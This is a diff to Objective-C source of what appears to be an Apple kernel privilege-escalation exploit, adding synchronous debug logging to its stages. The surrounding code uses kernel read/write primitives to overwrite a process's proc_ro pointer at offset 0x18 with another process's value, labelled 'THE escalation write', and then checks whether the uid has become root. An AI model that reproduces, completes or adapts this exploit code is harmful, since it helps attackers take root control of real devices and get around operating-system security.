@@ -1671,6 +1671,12 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     [self append:[NSString stringWithFormat:
         @"B2 target=%@ target_proc_ro=%#llx writeTestOK=%d",
         targetName, targetProcRo, writeTestOK ? 1 : 0]];
+    // v91: synchronous log write — no ANE ops between A5 and B3 means the
+    // main queue never pumps, so dispatch_async append: blocks stay queued.
+    // writeRunLog: bypasses the queue and fsyncs directly.
+    [self writeRunLog:[NSString stringWithFormat:
+        @"B2_SYNC target=%@ proc_ro=%#llx writeOK=%d heapOK=%d",
+        targetName, targetProcRo, writeTestOK ? 1 : 0, heapWriteOK ? 1 : 0]];
 
     // v65: no bulk session to end — kread64 path, no KBULK
 
@@ -1685,6 +1691,11 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     [self append:[NSString stringWithFormat:
         @"B3 PLAN proc=%#llx heapTarget=%d socketActive=%d f2b=%d heapWriteOK=%d",
         p, heapTarget ? 1 : 0, socketActive ? 1 : 0,
+        f2bReady ? 1 : 0, heapWriteOK ? 1 : 0]];
+    // v91: sync log B3 PLAN
+    [self writeRunLog:[NSString stringWithFormat:
+        @"B3_SYNC PLAN heap=%d socket=%d f2b=%d heapOK=%d",
+        heapTarget ? 1 : 0, socketActive ? 1 : 0,
         f2bReady ? 1 : 0, heapWriteOK ? 1 : 0]];
     if ([self chainLooksLikeKernelPointer:targetProcRo] &&
         [self chainLooksLikeKernelPointer:myProcRo] && p) {
@@ -1708,6 +1719,10 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             [self append:[NSString stringWithFormat:
                 @"B3 REDIRECT proc=%#llx +0x18: %#llx -> %#llx route=%@",
                 p, myProcRo, targetProcRo, route]];
+            // v91: sync log the write attempt — this is THE escalation write
+            [self writeRunLog:[NSString stringWithFormat:
+                @"B3_SYNC FIRE addr=%#llx val=%#llx route=%@",
+                p + 0x18, targetProcRo, route]];
             if (socketActive) {
                 writeStatus = krw_kwritebuf(p + 0x18, &targetProcRo,
                                             sizeof(targetProcRo));
@@ -1717,6 +1732,9 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 writeStatus = krw_kwrite64_exact(p + 0x18, targetProcRo);
             }
             fprintf(stderr, "INTEGRAL B3: write status=%d\n", writeStatus);
+            // v91: sync log the write result immediately
+            [self writeRunLog:[NSString stringWithFormat:
+                @"B3_SYNC WRITE status=%d", writeStatus]];
             [self append:[NSString stringWithFormat:
                 @"B3 REDIRECT status=%d error=%@", writeStatus,
                 writeStatus == KRWStatusOK ? @"none" : krw_last_error()]];
@@ -1727,6 +1745,10 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             escalated = (newUID == 0);
             fprintf(stderr, "INTEGRAL B3: RESULT uid=%u euid=%u gid=%u root=%d\n",
                 newUID, newEUID, newGID, escalated ? 1 : 0);
+            // v91: sync log the uid result — THE moment of truth
+            [self writeRunLog:[NSString stringWithFormat:
+                @"B3_SYNC RESULT uid=%u euid=%u gid=%u ROOT=%d",
+                newUID, newEUID, newGID, escalated ? 1 : 0]];
             [self append:[NSString stringWithFormat:
                 @"B3 uid=%u euid=%u gid=%u ROOT=%d", newUID, newEUID, newGID,
                 escalated ? 1 : 0]];
